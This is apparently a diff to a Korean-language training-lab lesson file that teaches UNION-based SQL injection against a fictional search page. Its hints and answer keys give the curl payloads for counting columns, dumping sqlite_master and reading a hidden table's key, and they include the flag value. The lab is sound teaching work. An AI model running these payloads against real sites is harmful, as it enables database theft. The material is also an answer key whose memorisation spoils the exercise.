@@ -3,7 +3,7 @@ order: 5
 minutes: 6
 briefing: |
   이 검색창은 menu 표만 뒤진다. 하지만 `UNION`은 다른 SELECT의 줄을 결과 밑에 붙이는 말이다.
-  먼저 `curl -i "hood.lab/search?q=' UNION SELECT 1 --"`를 보내고 서버가 뭐라는지 읽어라.
+  먼저 `curl -i -G --data-urlencode "q=' UNION SELECT 1 --" hood.lab/search`를 보내고 서버가 뭐라는지 읽어라.
   뒷방 열쇠가 DB 어딘가에 있다. SQLite는 표 목록을 `sqlite_master` 표(name, sql 열)에 적어 둔다.
 user: rookie
 cwd: /home/rookie
@@ -42,9 +42,9 @@ goals:
           → UNION 앞뒤의 열 개수가 달라요. (앞 2개, 뒤 1개)
     hint:
       direction: "따옴표로 닫고, `UNION SELECT 1`을 잇고, 남는 따옴표는 주석으로 버린다. `SELECT 1`은 '1 한 칸짜리 줄'이다."
-      command: '`curl "hood.lab/search?q='' UNION SELECT 1 --"`의 응답을 `>`로 담는다.'
+      command: '`curl -G --data-urlencode "q='' UNION SELECT 1 --" hood.lab/search`의 응답을 `>`로 담는다.'
       answer:
-        - curl "hood.lab/search?q=' UNION SELECT 1 --" > ~/count.txt
+        - curl -G --data-urlencode "q=' UNION SELECT 1 --" hood.lab/search > ~/count.txt
   - id: tables
     text: "이 DB에 있는 표의 목록(이름과 모양)을 ~/tables.txt에 저장하기"
     check:
@@ -55,9 +55,9 @@ goals:
         backroom | CREATE TABLE backroom (owner, door_key)
     hint:
       direction: "SQLite는 자기 표들의 목록을 `sqlite_master`라는 표에 적어 둔다. 거기 `name`과 `sql` 두 열이 있다. 마침 두 칸이군."
-      command: "`' UNION SELECT 열, 열 FROM sqlite_master --` 꼴이다."
+      command: '`curl -G --data-urlencode "q='' UNION SELECT 열, 열 FROM sqlite_master --" hood.lab/search` 꼴이다.'
       answer:
-        - curl "hood.lab/search?q=' UNION SELECT name, sql FROM sqlite_master --" > ~/tables.txt
+        - curl -G --data-urlencode "q=' UNION SELECT name, sql FROM sqlite_master --" hood.lab/search > ~/tables.txt
   - id: key
     text: "hoodman의 뒷방 열쇠 글자를 ~/key.txt에 적기"
     check: { type: file_text, path: /home/rookie/key.txt, equals: "RED-HORN-666" }
@@ -65,7 +65,7 @@ goals:
       direction: "표 목록에 menu 말고 무엇이 있었나? 괄호 안이 그 표의 열 이름이다. 그 두 열을 붙여 오면 된다."
       command: "`' UNION SELECT owner, door_key FROM 표 --`로 읽고, 열쇠는 `echo 글자 > 파일`로 적는다."
       answer:
-        - curl "hood.lab/search?q=' UNION SELECT owner, door_key FROM backroom --"
+        - curl -G --data-urlencode "q=' UNION SELECT owner, door_key FROM backroom --" hood.lab/search
         - echo RED-HORN-666 > ~/key.txt
 mistakes:
   - {
